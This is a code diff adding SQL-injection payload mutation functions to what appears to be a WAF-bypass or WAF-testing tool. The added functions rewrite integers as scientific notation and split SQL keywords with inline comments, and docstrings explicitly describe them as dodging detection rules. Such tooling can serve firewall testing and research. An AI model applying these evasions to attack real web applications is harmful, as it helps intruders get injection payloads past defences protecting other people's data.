@@ -156,3 +156,30 @@ def versioned_comment(payload: str, rng: random.Random) -> str:
     MySQL EXECUTES code inside `/*! ... */`; many WAF regexes skip comments."""
     pattern = re.compile("|".join(_SQL_KEYWORDS), re.IGNORECASE)
     return pattern.sub(lambda m: f"/*!50000{m.group(0)}*/", payload, count=1)
+
+
+# --- extended action space (see registry.EXTENDED_MUTATIONS) ---------------
+
+def scientific_notation(payload: str, rng: random.Random) -> str:
+    """Rewrite an integer in scientific form:  1 -> 1e0  (equals 1 to the DB).
+
+    Dodges rules that look for the literal digit / `0x` / `(SELECT n)` forms."""
+    ms = list(re.finditer(r"\b\d+\b", payload))
+    if not ms:
+        return payload
+    m = rng.choice(ms)
+    return payload[:m.start()] + m.group() + "e0" + payload[m.end():]
+
+
+def comment_split_all_keywords(payload: str, rng: random.Random) -> str:
+    """Inject `/**/` inside EVERY SQL keyword (stronger than splitting just one):
+    UNION SELECT -> UN/**/ION SE/**/LECT."""
+    out = payload
+    for kw in _SQL_KEYWORDS:
+        if len(kw) > 2:
+            out = re.sub(
+                kw,
+                lambda m: m.group()[: len(m.group()) // 2] + "/**/" + m.group()[len(m.group()) // 2:],
+                out, flags=re.IGNORECASE,
+            )
+    return out
